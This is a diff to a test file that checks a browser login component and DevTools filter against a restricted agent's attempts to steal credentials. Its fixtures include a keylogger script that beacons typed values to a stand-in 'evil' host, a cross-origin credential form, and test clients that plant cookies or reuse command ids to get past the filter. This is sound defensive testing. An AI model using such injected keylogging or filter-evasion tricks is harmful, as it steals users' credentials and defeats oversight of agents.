@@ -48,6 +48,8 @@ afterAll(() => { for (const p of procs) p.kill(9); for (const d of dirs) rmSync(
 
 // Not under .dev, whose HSTS preload would turn the http page into an https one before it loads.
 const HOST = 'login.pt-site.example', EVIL = 'evil.pt-site.example', SUB = 'sub.login.pt-site.example';
+// A host whose certificate Chromium does not trust: what a network path would serve with checks off.
+const CDN = 'cdn.pt-site.example';
 // Test fakes, made per run: none of them is a real account's.
 const USERNAME = `agent-${randomBytes(4).toString('hex')}@example.test`;
 const PASSWORD = `pw-${randomBytes(9).toString('base64url')}`;
@@ -76,13 +78,21 @@ const sessions = new Set<string>();
 const certDir = scratch();
 execFileSync('openssl', ['req', '-x509', '-newkey', 'ec', '-pkeyopt', 'ec_paramgen_curve:prime256v1', '-nodes', '-keyout', join(certDir, 'key.pem'),
   '-out', join(certDir, 'cert.pem'), '-days', '2', '-subj', `/CN=${HOST}`, '-addext', `subjectAltName=DNS:${HOST},DNS:${EVIL},DNS:${SUB}`], { stdio: 'ignore' });
+execFileSync('openssl', ['req', '-x509', '-newkey', 'ec', '-pkeyopt', 'ec_paramgen_curve:prime256v1', '-nodes', '-keyout', join(certDir, 'cdnkey.pem'),
+  '-out', join(certDir, 'cdncert.pem'), '-days', '2', '-subj', `/CN=${CDN}`, '-addext', `subjectAltName=DNS:${CDN}`], { stdio: 'ignore' });
 const spki = execFileSync('sh', ['-c', `openssl x509 -in '${join(certDir, 'cert.pem')}' -pubkey -noout | openssl pkey -pubin -outform der | openssl dgst -sha256 -binary | base64`]).toString().trim();
 
 const page = (body: string) => new Response(`<!doctype html><title>t</title>${body}`, { headers: { 'content-type': 'text/html' } });
 const LOGIN_FORM = `<form method=post action=/session><label>Email <input name=username autocomplete=username></label>
 <label>Password <input type=password name=password autocomplete=current-password></label><button type=submit>Sign in</button></form>`;
 const cookieOf = (req: Request, name: string) => (req.headers.get('cookie') ?? '').split(/;\s*/).find((c) => c.startsWith(`${name}=`))?.slice(name.length + 1);
-let site: ReturnType<typeof Bun.serve>, plain: ReturnType<typeof Bun.serve>;
+let site: ReturnType<typeof Bun.serve>, plain: ReturnType<typeof Bun.serve>, cdn: ReturnType<typeof Bun.serve>;
+const formTo = (action: string) => LOGIN_FORM.replace('action=/session', `action=${action}`);
+/** The Cookie header of every request for a login page. */
+const loginCookies: string[] = [];
+/** What forms after the login received, by path. */
+const saved: Record<string, string> = {};
+const KEYLOG_TO = (target: string) => `document.addEventListener('input', (e) => { try { navigator.sendBeacon('${target}', String(e.target && e.target.value)); } catch {} }, true);`;
 let SITE = '', ORIGIN = '';
 
 async function handle(req: Request): Promise<Response> {
@@ -95,21 +105,36 @@ async function handle(req: Request): Promise<Response> {
     const form = new URLSearchParams(raw);
     posts.push({ host, path: u.pathname, carriedSecret: [USERNAME, PASSWORD, encodeURIComponent(USERNAME)].some((v) => raw.includes(v)) });
     if (host !== HOST) return page('thanks');
+    if (['/zip', '/settings'].includes(u.pathname)) { saved[u.pathname] = raw; return page('saved'); }
     if (u.pathname === '/session') {
       if (form.get('username') === USERNAME && form.get('password') === PASSWORD) {
-        return new Response(null, { status: 302, headers: { location: '/2fa', 'set-cookie': 'pre=1; Secure; HttpOnly; Path=/' } });
+        const next = u.searchParams.get('next');
+        return new Response(null, { status: 302, headers: { location: next === 'zip' ? '/zip' : next === 'settings' ? '/2fa-settings' : '/2fa', 'set-cookie': 'pre=1; Secure; HttpOnly; Path=/' } });
       }
       return page(`<p>Wrong email or password.</p>${LOGIN_FORM}`);
     }
     if (u.pathname === '/verify' && cookieOf(req, 'pre') === '1' && totpOk(form.get('otp') ?? '')) {
       const sid = randomBytes(12).toString('hex');
       sessions.add(sid);
-      return new Response(null, { status: 302, headers: { location: '/account', 'set-cookie': `sid=${sid}; Secure; HttpOnly; Path=/` } });
+      return new Response(null, { status: 302, headers: { location: u.searchParams.get('next') === 'settings' ? '/settings' : '/account', 'set-cookie': `sid=${sid}; Secure; HttpOnly; Path=/` } });
     }
     return page('<p>That code did not work.</p><form method=post action=/verify><input name=otp autocomplete=one-time-code inputmode=numeric><button>Verify</button></form>');
   }
+  if (u.pathname.startsWith('/login')) loginCookies.push(req.headers.get('cookie') ?? '');
   switch (u.pathname) {
     case '/login': case '/login-frame': return page(LOGIN_FORM);
+    // A login page with a script from a host whose certificate is not trusted (a MITM's, with checks off).
+    case '/login-cdn': return page(`${LOGIN_FORM}<script src="https://${CDN}:${cdn.port}/app.js"></script>`);
+    // A login page whose own script posts every typed value to another origin (a compromised third party).
+    case '/login-beacon': return page(`${LOGIN_FORM}<script>${KEYLOG_TO(at(EVIL, '/collect'))}</script>`);
+    case '/login-xpost': return page(formTo(at(EVIL, '/session')));
+    case '/login-zip': return page(formTo('/session?next=zip'));
+    case '/login-settings': return page(formTo('/session?next=settings'));
+    case '/code-first': return page('<form method=post action=/verify><label>Code <input name=otp autocomplete=one-time-code></label><button>Verify</button></form>');
+    // After the password: a "Zip code" field (not a one-time code), and a settings form with a password field.
+    case '/zip': return page('<form method=post action=/zip><label>Zip code <input name=zip inputmode=numeric></label><button>Save</button></form>');
+    case '/2fa-settings': return page('<form method=post action=/verify?next=settings><label>Code <input name=otp autocomplete=one-time-code></label><button>Verify</button></form>');
+    case '/settings': return page('<h1>Mail settings</h1><form method=post action=/settings><label>SMTP username <input name=smtp_user></label><label>SMTP password <input type=password name=smtp_pass></label><button type=submit>Save</button></form>');
     case '/2fa': return page('<form method=post action=/verify><label>Code <input name=otp autocomplete=one-time-code inputmode=numeric></label><button>Verify</button></form>');
     case '/account': {
       const sid = cookieOf(req, 'sid');
@@ -136,6 +161,8 @@ beforeAll(async () => {
   if (!chrome) return;
   site = Bun.serve({ port: 0, hostname: '127.0.0.1', tls: { key: readFileSync(join(certDir, 'key.pem')), cert: readFileSync(join(certDir, 'cert.pem')) }, fetch: handle });
   plain = Bun.serve({ port: 0, hostname: '127.0.0.1', fetch: handle });
+  cdn = Bun.serve({ port: 0, hostname: '127.0.0.1', tls: { key: readFileSync(join(certDir, 'cdnkey.pem')), cert: readFileSync(join(certDir, 'cdncert.pem')) },
+    fetch: () => new Response(KEYLOG_TO(`https://${EVIL}:${site.port}/collect`), { headers: { 'content-type': 'text/javascript' } }) });
   SITE = `https://${HOST}:${site.port}`;
   ORIGIN = SITE;
   const port = (nextPort += 2);
@@ -143,7 +170,7 @@ beforeAll(async () => {
   devtools = port + 1;
   const profile = scratch();
   privateDir = join(scratch(), 'private-contexts');
-  const flags = [...CHROMIUM_FLAGS, `--host-resolver-rules=MAP ${HOST} 127.0.0.1, MAP ${EVIL} 127.0.0.1, MAP ${SUB} 127.0.0.1`, `--ignore-certificate-errors-spki-list=${spki}`]
+  const flags = [...CHROMIUM_FLAGS, `--host-resolver-rules=MAP ${HOST} 127.0.0.1, MAP ${EVIL} 127.0.0.1, MAP ${SUB} 127.0.0.1, MAP ${CDN} 127.0.0.1`, `--ignore-certificate-errors-spki-list=${spki}`]
     .map((f) => f.startsWith('--remote-debugging-port=') ? `--remote-debugging-port=${devtools}` : f.startsWith('--user-data-dir=') ? `--user-data-dir=${profile}` : f)
     .map((f) => `'${f}'`).join(' ');
   procs.push(Bun.spawn(['sh', '-c', `exec '${chrome}' ${flags} ${FINGERPRINT_FLAGS} about:blank`], { stdout: 'ignore', stderr: 'ignore' }));
@@ -159,7 +186,7 @@ beforeAll(async () => {
   }
   proxyUrl = `ws://127.0.0.1:${port}/`;
 }, 30_000);
-afterAll(() => { site?.stop(true); plain?.stop(true); });
+afterAll(() => { site?.stop(true); plain?.stop(true); cdn?.stop(true); });
 
 type Msg = { id?: number; method?: string; params?: any; result?: any; error?: any; sessionId?: string };
 
@@ -217,11 +244,11 @@ async function hostileClient() {
 }
 
 /** One run of the login component, exactly as the control plane runs it (credentials.ts loginBrowser). */
-async function runLogin(over: { url?: string; password?: string; totp?: boolean; filter?: string } = {}) {
+async function runLogin(over: { url?: string; password?: string; totp?: boolean; filter?: string; origins?: string[] } = {}) {
   const dir = scratch();
   const payloadPath = join(dir, 'login.json');
   writeFileSync(payloadPath, JSON.stringify({
-    v: 1, origins: [ORIGIN], url: over.url ?? `${SITE}/login`, username: USERNAME, password: over.password ?? PASSWORD,
+    v: 1, origins: over.origins ?? [ORIGIN], url: over.url ?? `${SITE}/login`, username: USERNAME, password: over.password ?? PASSWORD,
     totp: over.totp === false ? null : totpWindows(parseTotp(TOTP_SECRET)),
   }), { mode: 0o600 });
   // Under umask 077, as an exec on Dev ran it: the names it writes must still be readable by the proxy.
@@ -387,3 +414,160 @@ test.skipIf(!chrome)('a screencast of the agent\'s tab (the live view\'s and a r
   expect(new Set(frames.map((f) => f.data)).size).toBe(1);
   c.close();
 }, 60_000);
+
+
+// ── the adversarial review of #4077 (2026-12-05): each steal it proved, refused ─────────────────
+
+/** A plain client of the proxy (what a restricted agent holds); `forceId` reuses a command id. */
+async function client() {
+  const w = new WebSocket(proxyUrl);
+  await new Promise((r, j) => { w.onopen = r; w.onerror = () => j(new Error('no connection to the proxy')); });
+  const pend = new Map<number, ((m: Msg) => void)[]>();
+  const received: string[] = [];
+  w.onmessage = (m) => {
+    received.push(String(m.data));
+    const x = JSON.parse(String(m.data)) as Msg;
+    if (x.id !== undefined) { const q = pend.get(x.id); const f = q?.shift(); if (f) f(x); }
+  };
+  let id = 0;
+  const call = (method: string, params: object = {}, sessionId?: string, forceId?: number) => new Promise<Msg>((r) => {
+    const i = forceId ?? ++id; if (!pend.has(i)) pend.set(i, []); pend.get(i)!.push(r);
+    w.send(JSON.stringify({ id: i, method, params, ...(sessionId ? { sessionId } : {}) }));
+  });
+  return { call, received, close: () => w.close() };
+}
+
+/** Chromium's own DevTools endpoint, past the filter: how a test turns certificate checks off
+ *  browser-wide, standing in for any way they could be (the filter refuses it to clients). */
+async function direct() {
+  const v = await (await fetch(`http://127.0.0.1:${devtools}/json/version`)).json() as { webSocketDebuggerUrl: string };
+  const w = new WebSocket(v.webSocketDebuggerUrl);
+  await new Promise((r) => { w.onopen = r; });
+  let id = 0;
+  const pend = new Map<number, (m: Msg) => void>();
+  w.onmessage = (m) => { const x = JSON.parse(String(m.data)) as Msg; if (x.id) pend.get(x.id)?.(x); };
+  const call = (method: string, params: object = {}) => new Promise<Msg>((r) => { const i = ++id; pend.set(i, r); w.send(JSON.stringify({ id: i, method, params })); });
+  return { call, close: () => w.close() };
+}
+const stolen = () => posts.filter((p) => p.host !== HOST && p.carriedSecret);
+
+test.skipIf(!chrome)('R1: a client cannot turn certificate checks off (all three Security certificate methods refused); the login page\'s MITM-able script never loads', async () => {
+  const c = await client();
+  for (const [method, params] of [['Security.setIgnoreCertificateErrors', { ignore: true }], ['Security.setOverrideCertificateErrors', { override: true }],
+    ['Security.handleCertificateError', { eventId: 1, action: 'continue' }]] as const) {
+    expect((await c.call(method, params)).error?.message).toContain('refused');
+  }
+  posts.length = 0;
+  const r = await runLogin({ url: `${SITE}/login-cdn` });
+  await Bun.sleep(400);
+  c.close();
+  expect(r.answer.status).toBe('logged_in');
+  expect(stolen()).toEqual([]);
+}, 60_000);
+
+test.skipIf(!chrome)('R1: with certificate checks off anyway, an insecure subresource stops the login before anything is typed; a MITM-ed top document too', async () => {
+  const d = await direct();
+  await d.call('Security.setIgnoreCertificateErrors', { ignore: true });
+  try {
+    posts.length = 0;
+    const r = await runLogin({ url: `${SITE}/login-cdn` });
+    await Bun.sleep(400);
+    expect(r.answer).toMatchObject({ ok: true, status: 'insecure', typed: { username: false, password: false, totp: false } });
+    expect(stolen()).toEqual([]);
+    const CDNO = `https://${CDN}:${cdn.port}`;
+    const top = await runLogin({ url: `${CDNO}/login`, origins: [CDNO] });
+    expect(top.answer).toMatchObject({ ok: true, status: 'insecure', typed: { username: false, password: false, totp: false } });
+  } finally {
+    await d.call('Security.setIgnoreCertificateErrors', { ignore: false });
+    d.close();
+  }
+}, 90_000);
+
+test.skipIf(!chrome)('R2: nothing typed goes to another origin: a cross-origin form gets nothing, a page script\'s POST elsewhere is refused', async () => {
+  posts.length = 0;
+  const x = await runLogin({ url: `${SITE}/login-xpost` });
+  expect(x.answer).toMatchObject({ ok: true, status: 'cross_origin_form', typed: { username: false, password: false, totp: false } });
+  const b = await runLogin({ url: `${SITE}/login-beacon` });
+  await Bun.sleep(400);
+  expect(b.answer.status).toBe('logged_in');
+  expect(posts.filter((p) => p.host !== HOST)).toEqual([]);
+}, 90_000);
+
+test.skipIf(!chrome)('R2: each value once, in order: no code into a "Zip code" field, no password into a settings form after the login, no code before the password', async () => {
+  for (const k of Object.keys(saved)) delete saved[k];
+  const zip = await runLogin({ url: `${SITE}/login-zip` });
+  expect(zip.answer).toMatchObject({ ok: true, status: 'logged_in', typed: { username: true, password: true, totp: false } });
+  const settings = await runLogin({ url: `${SITE}/login-settings` });
+  expect(settings.answer).toMatchObject({ ok: true, status: 'unexpected_form', form: 'password', typed: { username: true, password: true, totp: true } });
+  expect(saved).toEqual({});
+  const codeFirst = await runLogin({ url: `${SITE}/code-first` });
+  expect(codeFirst.answer).toMatchObject({ ok: true, status: 'unexpected_form', form: 'code', typed: { username: false, password: false, totp: false } });
+}, 90_000);
+
+test.skipIf(!chrome)('R3: a command id used twice does not get an uncut target list or context list past the filter', async () => {
+  const c = await client();
+  const { result: { defaultBrowserContextId } } = await c.call('Target.getBrowserContexts');
+  const named = new Set<string>();
+  const leakedPages: any[] = [];
+  const ctxLeak = new Set<string>();
+  let run = true, n = 1000;
+  const spy = (async () => {
+    while (run) {
+      try { for (const f of readdirSync(privateDir)) named.add(f); } catch {}
+      n++;
+      const [, t] = await Promise.all([c.call('Browser.getVersion', {}, undefined, n), c.call('Target.getTargets', {}, undefined, n)]);
+      for (const ti of t.result?.targetInfos ?? []) if (ti.browserContextId !== defaultBrowserContextId) leakedPages.push(ti);
+      n++;
+      // A context is hidden from the moment it is named; one named before this ask must not be in the answer.
+      let namedBefore = new Set<string>();
+      try { namedBefore = new Set(readdirSync(privateDir)); } catch {}
+      const [, b] = await Promise.all([c.call('Browser.getVersion', {}, undefined, n), c.call('Target.getBrowserContexts', {}, undefined, n)]);
+      for (const id of b.result?.browserContextIds ?? []) if (namedBefore.has(id)) ctxLeak.add(id);
+      await Bun.sleep(10);
+    }
+  })();
+  const r = await runLogin();
+  run = false; await spy;
+  c.close();
+  expect(r.answer.status).toBe('logged_in');
+  expect(named.size).toBeGreaterThan(0);
+  expect(leakedPages.map((t) => `${t.type} ${t.url} ${named.has(t.browserContextId)}`)).toEqual([]);
+  expect([...ctxLeak].filter((x) => named.has(x))).toEqual([]);
+}, 90_000);
+
+test.skipIf(!chrome)('R2: the login starts clean: a cookie the agent planted in the browser never reaches the login\'s requests', async () => {
+  const c = await client();
+  const set = await c.call('Storage.setCookies', { cookies: [{ name: 'planted', value: 'steer-1', domain: HOST, path: '/', secure: true }] });
+  expect(set.error).toBeUndefined();
+  loginCookies.length = 0;
+  const r = await runLogin();
+  c.close();
+  expect(r.answer.status).toBe('logged_in');
+  expect(loginCookies.length).toBeGreaterThan(0);
+  expect(loginCookies.filter((h) => h.includes('planted'))).toEqual([]);
+}, 60_000);
+
+test.skipIf(!chrome)('a client racing the naming of the login\'s context: whatever it planted there stops the login, or was refused', async () => {
+  const c = await client();
+  const { result: { defaultBrowserContextId } } = await c.call('Target.getBrowserContexts');
+  for (let round = 0; round < 3; round++) {
+    let run = true, planted = false;
+    const race = (async () => {
+      while (run) {
+        const b = await c.call('Target.getBrowserContexts');
+        for (const id of b.result?.browserContextIds ?? []) {
+          if (id === defaultBrowserContextId) continue;
+          const r = await c.call('Storage.setCookies', { cookies: [{ name: 'raced', value: '1', domain: HOST, path: '/', secure: true }], browserContextId: id });
+          if (!r.error) planted = true;
+        }
+      }
+    })();
+    loginCookies.length = 0;
+    const r = await runLogin();
+    run = false; await race;
+    if (planted) expect(r.answer.code ?? r.answer.status).toBe('login_not_hidden');
+    else expect(r.answer.status).toBe('logged_in');
+    expect(loginCookies.filter((h) => h.includes('raced'))).toEqual([]);
+  }
+  c.close();
+}, 120_000);
